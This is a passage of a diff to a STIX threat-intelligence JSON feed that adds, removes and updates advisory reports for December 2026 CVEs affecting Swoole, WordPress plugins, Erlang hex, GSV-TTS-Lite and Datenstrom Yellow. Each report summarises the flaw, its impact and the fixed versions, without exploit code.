Linux to version 2026.9.2410 or later immediately.\n- For developers, replace `child_process.exec()` with `child_process.execFile()` when handling external system commands to prevent shell interpretation of arguments.\n- Implement strict allow-listing for URL schemes (e.g., limit to `http:` and `https:`) before passing values to system calls.\n",
-      "published": "2026-11-02T13:26:29.000Z",
-      "labels": [
-        "command-injection",
-        "desktop-app",
-        "linux",
-        "rce"
-      ],
-      "object_refs": [
-        "attack-pattern--7013871c-d448-55a4-81ed-cffcce61c4ef",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "indicator--f7e8b78c-b777-5c13-b115-24a498fe46ab",
-        "software--9d42b2f8-113b-5178-bb15-ccf3fef1cb25",
-        "vulnerability--d195a5f9-05a7-5c59-97db-961099052f23"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-11-02-topluyo-rce",
-          "url": "https://feed.craftedsignal.io/briefs/2026-11-topluyo-rce/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-115904"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://sploitus.com/exploit?id=0EA6C5A8-77C6-5E7E-9B86-1DDDE014E8AA"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://sploitus.com/exploit?id=0EA6C5A8-77C6-5E7E-9B86-1DDDE014E8AA\u0026utm_source=rss\u0026utm_medium=rss"
-        }
-      ],
-      "confidence": 95,
-      "x_craftedsignal_brief_id": "brief-2026-11-02-topluyo-rce",
-      "x_craftedsignal_event_id": "brief-2026-11-02-topluyo-rce",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-11-topluyo-rce/",
-      "x_craftedsignal_activity_at": "2026-11-02T13:26:29.000Z",
-      "x_craftedsignal_severity": "critical",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 9.6,
-      "x_craftedsignal_epss_max": 0.00743,
-      "x_craftedsignal_kev_status": "false"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--24299800-a2fb-507b-ab98-01139b21f60f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-14T06:17:38.000Z",
@@ -223584,6 +223774,47 @@
       },
       "x_craftedsignal_cvss_max": 7.5,
       "x_craftedsignal_epss_max": 0.00719,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--2596df15-9dc6-5deb-9c31-0317ded77f0b",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:39:41.000Z",
+      "modified": "2026-12-02T13:39:41.000Z",
+      "name": "Swoole: Out-of-bounds read in swoole_http_server_coro.cc (CVE-2026-142097)",
+      "description": "## Overview\nSwoole versions before 6.1.14 and 6.2.x before 6.2.7 contain an out-of-bounds read vulnerability in the onAccept() function of swoole_http_server_coro.cc. This flaw occurs when the server mishandles requests prefixed with CRLFCRLF.\n\n## Attack Chain\nRemote unauthenticated attackers can send a specially crafted request prefixed with CRLFCRLF to exploit this vulnerability. No user interaction or specific privileges are required for exploitation.\n\n## Impact\nSuccessful exploitation allows an attacker to cause getContent() to return up to 64 KB of heap memory. This can result in the exposure of sensitive data, such as Authorization and Cookie headers from other connections, or induce a denial-of-service condition by crashing the server.\n\n## Recommendation\nUpgrade to version 6.1.14 or later, or 6.2.7 or later, to resolve this vulnerability.",
+      "published": "2026-12-02T13:39:41.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--b29a6e7e-2f78-593c-ba77-8420d4309cc2",
+        "software--fda99de2-d856-5605-8f06-9b93dc8ca933",
+        "vulnerability--be307736-1013-5f52-844b-59a26f3c76e4"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142097",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-oob-read-cve-2026-142097/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142097"
+        }
+      ],
+      "confidence": 60,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142097",
+      "x_craftedsignal_event_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142097",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-oob-read-cve-2026-142097/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:39:41.000Z",
+      "x_craftedsignal_severity": "medium",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 9.1,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -250460,6 +250691,52 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--435bbf8b-5247-59df-8b02-1836ac2e336d",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:09.000Z",
+      "modified": "2026-12-02T13:40:09.000Z",
+      "name": "Swoole: HTTP/2 header callback memory leak (CVE-2026-142095)",
+      "description": "## Overview\nSwoole versions before 6.1.14 and 6.2.x before 6.2.7 are vulnerable to a memory leak during the processing of HTTP/2 headers. The vulnerability exists in the header callback mechanism, which fails to free memory when copying repeated ':path' pseudo-headers.\n\n## Impact\nRemote unauthenticated attackers can exploit this flaw by sending HEADERS frames that utilize HPACK dynamic-table references to repeat ':path' pseudo-headers. This leads to rapid memory exhaustion of several megabytes per request, causing server workers to terminate and resulting in a denial-of-service (DoS) condition.\n\n## Recommendation\n- Upgrade to Swoole version 6.1.14 or later to address the vulnerability in the 6.1.x branch.\n- Upgrade to Swoole version 6.2.7 or later to address the vulnerability in the 6.2.x branch.",
+      "published": "2026-12-02T13:40:09.000Z",
+      "object_refs": [
+        "attack-pattern--15983b63-d99e-55d9-9324-bf68f3de5563",
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--c27993e7-59bf-5fe1-a852-e32782323991",
+        "software--fda99de2-d856-5605-8f06-9b93dc8ca933",
+        "vulnerability--f967e187-cfc2-5817-a5ef-79ac822ad382"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-swoole-memory-leak-cve-2026-142095",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-memory-leak-cve-2026-142095/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-142095"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142095"
+        }
+      ],
+      "confidence": 40,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-swoole-memory-leak-cve-2026-142095",
+      "x_craftedsignal_event_id": "brief-2026-12-02-swoole-memory-leak-cve-2026-142095",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-memory-leak-cve-2026-142095/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:09.000Z",
+      "x_craftedsignal_severity": "low",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--43635311-6fd3-5ccb-97e4-8bb5b71126f2",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-14T14:55:28.000Z",
@@ -252422,6 +252699,7 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
+      "x_craftedsignal_epss_max": 0.01119,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -253758,6 +254036,7 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
+      "x_craftedsignal_epss_max": 0.01174,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -268769,6 +269048,50 @@
       },
       "x_craftedsignal_cvss_max": 8.8,
       "x_craftedsignal_epss_max": 0.85129,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--585af5cc-9c80-5d5b-963a-7daeb51437e7",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:42.000Z",
+      "modified": "2026-12-02T13:40:42.000Z",
+      "name": "iHomefinder Optima Express Stored Cross-site Scripting (CVE-2026-129006)",
+      "description": "## Overview\n\nThe Optima Express plugin for WordPress is affected by a Stored Cross-site Scripting (XSS) vulnerability due to improper neutralization of user-supplied input during web page generation. This flaw permits an attacker to inject malicious scripts into the application, which may be rendered when viewed by other users.\n\n## Impact\n\nSuccessful exploitation may lead to the execution of arbitrary scripts in the browser session of a legitimate user. This can result in unauthorized actions being performed, potential session hijacking, or the theft of sensitive information depending on the context of the injected script.\n\n## Recommendation\n\nUpdate the Optima Express WordPress plugin to version 9.0.3 or later to remediate this vulnerability.",
+      "published": "2026-12-02T13:40:42.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--e5e237e7-bfb9-5fc8-9ee2-a26325eb11c4",
+        "vulnerability--3bbbab7a-6270-567a-9022-c64cede8471b"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-optima-express-xss-cve-2026-129006",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129006/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-129006"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129006"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-optima-express-xss-cve-2026-129006",
+      "x_craftedsignal_event_id": "brief-2026-12-02-optima-express-xss-cve-2026-129006",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129006/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:42.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.1,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -287252,63 +287575,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--6f09ae1c-1782-5c14-9bb0-366157ea2b07",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:38:07.000Z",
-      "modified": "2026-11-02T21:52:50.000Z",
-      "name": "Dell OpenManage Enterprise: OS Command Injection (CVE-2026-94349)",
-      "description": "Dell OpenManage Enterprise versions prior to 4.8.0 contain an Improper Neutralization of Special Elements used in an OS Command vulnerability (CVE-2026-94349). A low-privileged attacker with adjacent network access could potentially exploit this to achieve command execution.\n",
-      "published": "2026-11-02T13:38:07.000Z",
-      "labels": [
-        "cve",
-        "network",
-        "rce",
-        "vulnerability"
-      ],
-      "object_refs": [
-        "attack-pattern--e6e63efe-42b5-57bd-b4b7-a8415ab979eb",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--422a7661-5a25-5c4f-8860-74e7a90d96a9",
-        "vulnerability--336a9af3-c516-56c1-9ec9-c24870aa9cc3",
-        "vulnerability--5f7ce696-6637-5e0d-ab05-9afa26718eed"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-11-02-dell-openmanage-cve-2026-94349",
-          "url": "https://feed.craftedsignal.io/briefs/2026-11-dell-openmanage-cve-2026-94349/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://cyber.gc.ca/en/alerts-advisories/dell-security-advisory-av26-1110"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-91909"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-94349"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-11-02-dell-openmanage-cve-2026-94349",
-      "x_craftedsignal_event_id": "brief-2026-11-02-dell-openmanage-cve-2026-94349",
-      "x_craftedsignal_revision": 2,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-11-dell-openmanage-cve-2026-94349/",
-      "x_craftedsignal_activity_at": "2026-11-02T21:52:50.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 8,
-      "x_craftedsignal_epss_max": 0.02164,
-      "x_craftedsignal_kev_status": "false"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--6f0ee586-4c0f-57c6-a7d4-47b4d81a5ea8",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-12-01T13:07:27.000Z",
@@ -295624,6 +295890,53 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--79d5c971-1b9a-5dfb-903f-d2a552936e24",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:41:07.000Z",
+      "modified": "2026-12-02T13:41:07.000Z",
+      "name": "Hexpm and Erlang: Uncontrolled resource consumption and deserialization (CVE-2026-21619)",
+      "description": "## Overview\n\nCVE-2026-21619 affects multiple Erlang ecosystem packages, specifically hexpm hex_core, hexpm hex, and erlang rebar3. The vulnerability exists within the request-handling modules of these tools (hex_api:request/4, mix_hex_api:request/4, and r3_hex_api:request/4). Successful exploitation of this flaw allows an attacker to perform object injection and excessive resource allocation by providing untrusted data to these routines.\n\n## Impact\n\nThe vulnerability is classified with a CVSS v3.1 base score of 7.5. It can lead to uncontrolled resource consumption and object injection, potentially impacting system availability or leading to unauthorized state changes depending on the object structure handled by the affected applications.\n\n## Recommendation\n\n* Upgrade erlang rebar3 to version 3.27.0 or later.\n* Upgrade hexpm hex to version 2.3.2 or later.\n* Upgrade hexpm hex_core to version 0.12.1 or later.\n* Audit environments utilizing these packages for untrusted inputs being passed to the affected request handlers.",
+      "published": "2026-12-02T13:41:07.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--5dcc54be-7dff-57a0-9c83-9321fb14e2ed",
+        "software--b9f33861-a237-54c4-b1e8-8aead0798c6b",
+        "software--f939d93b-8634-599a-b2c8-2391d87b057d",
+        "vulnerability--a0217e3a-50cd-593c-973c-96841a8df754"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-cve-2026-21619",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-cve-2026-21619/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-21619"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-21619"
+        }
+      ],
+      "confidence": 40,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-cve-2026-21619",
+      "x_craftedsignal_event_id": "brief-2026-12-02-cve-2026-21619",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-cve-2026-21619/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:41:07.000Z",
+      "x_craftedsignal_severity": "low",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_epss_max": 0.00743,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--79d84577-6128-5aa5-940e-ad24abfe1cfa",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-26T17:08:39.000Z",
@@ -303750,6 +304063,50 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--822dd5b6-16b3-5c47-8500-9127a9355a37",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:37.000Z",
+      "modified": "2026-12-02T13:40:37.000Z",
+      "name": "iHomefinder Optima Express Reflected Cross-site Scripting (CVE-2026-129003)",
+      "description": "## Overview\n\nThe iHomefinder Optima Express plugin for WordPress contains a Reflected Cross-site Scripting (XSS) vulnerability. The vulnerability stems from improper neutralization of user-supplied input during web page generation. An attacker can exploit this by injecting malicious scripts that execute in the context of a victim's browser, potentially leading to unauthorized actions or data theft.\n\n## Impact\n\nSuccessful exploitation requires user interaction and allows an attacker to execute arbitrary scripts in the victim's session. The vulnerability carries a CVSS v3.1 base score of 7.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:L).\n\n## Recommendation\n\nUpgrade the Optima Express WordPress plugin to version 9.0.3 or later to remediate this vulnerability.",
+      "published": "2026-12-02T13:40:37.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--d94411dd-7627-5d44-be50-aceaefc5a691",
+        "vulnerability--12db1b63-9159-51fd-a66d-8cfdf3f11d37"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-optima-express-xss-cve-2026-129003",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129003/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-129003"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129003"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-optima-express-xss-cve-2026-129003",
+      "x_craftedsignal_event_id": "brief-2026-12-02-optima-express-xss-cve-2026-129003",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129003/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:37.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.1,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--82408539-1e5e-5752-b004-ec7d64fccac4",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-13T21:43:02.000Z",
@@ -304439,6 +304796,50 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--82c3eb4d-e9f1-5e55-b9fb-a35e7aeeabe9",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:39:34.000Z",
+      "modified": "2026-12-02T13:39:34.000Z",
+      "name": "Swoole: Out-of-bounds read in Redis server implementation (CVE-2026-142096)",
+      "description": "## Overview\n\nSwoole versions before 6.1.14 and 6.2.x before 6.2.7 contain an out-of-bounds read vulnerability in the `php_swoole_redis_server_onReceive()` function. The vulnerability is caused by the improper validation of RESP (Redis Serialization Protocol) bulk string lengths. Unauthenticated remote attackers can send specially crafted packets to exploit this flaw.\n\n## Impact\n\nSuccessful exploitation allows unauthenticated attackers to trigger an information disclosure by leaking adjacent worker heap memory or cause a denial-of-service by crashing worker processes using negative or oversized length values.\n\n## Recommendation\n\nUsers should update to the following fixed versions to remediate this vulnerability:\n- Upgrade Swoole to version 6.1.14 or later for the 6.1.x branch.\n- Upgrade Swoole to version 6.2.7 or later for the 6.2.x branch.",
+      "published": "2026-12-02T13:39:34.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--f5a8fab9-6d17-566e-9a78-fe641e28eada",
+        "vulnerability--ac5d792d-1143-5220-bd6e-35dae075631d"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142096",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-oob-read-cve-2026-142096/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-142096"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142096"
+        }
+      ],
+      "confidence": 95,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142096",
+      "x_craftedsignal_event_id": "brief-2026-12-02-swoole-oob-read-cve-2026-142096",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-swoole-oob-read-cve-2026-142096/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:39:34.000Z",
+      "x_craftedsignal_severity": "critical",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 9.1,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -309176,6 +309577,7 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
+      "x_craftedsignal_epss_max": 0.01142,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -320355,7 +320757,7 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
-      "x_craftedsignal_epss_max": 0.00844,
+      "x_craftedsignal_epss_max": 0.01095,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -323278,6 +323680,50 @@
         "confidence": "medium"
       },
       "x_craftedsignal_kev_status": "unknown"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--98be354c-7a3d-5ff5-950d-4423eeda0581",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:41:01.000Z",
+      "modified": "2026-12-02T13:41:01.000Z",
+      "name": "WP Directory Kit: Reflected Cross-site Scripting (CVE-2026-136110)",
+      "description": "## Overview\nWP Directory Kit (wpdirectorykit) contains an improper neutralization of input vulnerability, specifically reflected cross-site scripting (XSS). This issue affects all versions from the initial release through 1.6.3.\n\n## Impact\nAn unauthenticated attacker can exploit this vulnerability by injecting malicious scripts into the application. If successfully executed in a victim's browser session, this could result in unauthorized actions or access to sensitive information within the context of the user's session.\n\n## Recommendation\nUpgrade the WP Directory Kit WordPress plugin to version 1.6.5 or later. Verify that the update is successfully deployed across all environments using this plugin.",
+      "published": "2026-12-02T13:41:01.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--ea0763a7-154f-5f41-a30e-8b67694f989c",
+        "vulnerability--d958f9d3-4fbe-5075-aa9b-5446ed672f33"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-wp-directory-kit-xss-cve-2026-136110",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-wp-directory-kit-xss-cve-2026-136110/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-136110"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-136110"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-wp-directory-kit-xss-cve-2026-136110",
+      "x_craftedsignal_event_id": "brief-2026-12-02-wp-directory-kit-xss-cve-2026-136110",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-wp-directory-kit-xss-cve-2026-136110/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:41:01.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.1,
+      "x_craftedsignal_kev_status": "false"
     },
     {
       "type": "report",
@@ -326750,6 +327196,51 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.7,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--9c980cf3-323f-56ab-97c8-1978bcf6e16c",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:39:51.000Z",
+      "modified": "2026-12-02T13:39:51.000Z",
+      "name": "GSV-TTS-Lite unsafe deserialization (CVE-2026-142091)",
+      "description": "## Overview\nGSV-TTS-Lite versions before 0.4.8 contain an unsafe deserialization vulnerability in the gsv_tts/Loader.py component. An attacker can execute arbitrary code with the privileges of the user running the application by providing a maliciously crafted model checkpoint file.\n\n## Attack Chain\n1. Attacker creates a malicious .ckpt or .pth voice model file containing arbitrary payload code.\n2. Attacker distributes the file to a user of the vulnerable GSV-TTS-Lite software.\n3. The user initiates a process that triggers calls to get_gpt_weights() or load_sovits() within gsv_tts/Loader.py.\n4. The application processes the malicious file using an insecure pickle deserialization (weights_only=False).\n5. The payload executes within the user's execution context.\n\n## Impact\nSuccessful exploitation allows an attacker to execute arbitrary code on the victim's system, inheriting the permissions of the user running the GSV-TTS-Lite application. CVSS v3.1 metrics indicate high impact to confidentiality, integrity, and availability.\n\n## Recommendation\n- Upgrade GSV-TTS-Lite to version 0.4.8 or later.\n- Avoid loading untrusted or third-party .ckpt or .pth files in environments utilizing GSV-TTS-Lite versions prior to 0.4.8.",
+      "published": "2026-12-02T13:39:51.000Z",
+      "object_refs": [
+        "attack-pattern--0430c6d1-8cfb-5747-9d15-4549f2ef9669",
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--2bb2d1b6-200d-5cef-b344-fd070d77a04a",
+        "vulnerability--45a9bd8d-2229-5686-b9f6-95329fb17652"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-gsv-tts-lite-deserialization-cve-2026-142091",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-gsv-tts-lite-deserialization-cve-2026-142091/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-142091"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-142091"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-gsv-tts-lite-deserialization-cve-2026-142091",
+      "x_craftedsignal_event_id": "brief-2026-12-02-gsv-tts-lite-deserialization-cve-2026-142091",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-gsv-tts-lite-deserialization-cve-2026-142091/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:39:51.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.8,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -345022,6 +345513,7 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.1,
+      "x_craftedsignal_epss_max": 0.01027,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -347093,6 +347585,51 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.1,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
+      "id": "report--b490e021-4c8f-5fb6-9db8-b304676709c7",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:16.000Z",
+      "modified": "2026-12-02T13:40:16.000Z",
+      "name": "Datenstrom Yellow: CRLF injection in edit extension (CVE-2026-142098)",
+      "description": "## Overview\n\nDatenstrom Yellow versions 0.8.6 through 1.0.6 contain a CRLF injection vulnerability in the edit extension account action. The vulnerability allows an authenticated attacker with editor-level privileges to escalate to administrator status. By embedding line breaks in the language parameter, an attacker can inject Access settings or forged account blocks into the yellow-user.ini file, granting them unauthorized configuration and update rights.\n\n## Impact\n\nSuccessful exploitation allows an authenticated user with editor privileges to perform privilege escalation, resulting in full administrative control over the affected Datenstrom Yellow installation. This includes the ability to modify configurations and perform system updates.\n\n## Recommendation\n\n- Upgrade Datenstrom Yellow to version 1.0.7 or later to address the vulnerability documented in CVE-2026-142098.",
+      "published": "2026-12-02T13:40:16.000Z",
+      "object_refs": [
+        "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19",
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--8f844679-755f-5b2e-9846-978931b3817e",
+        "vulnerability--8af8a1ba-0328-5f04-b13e-3076fc956c3e"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
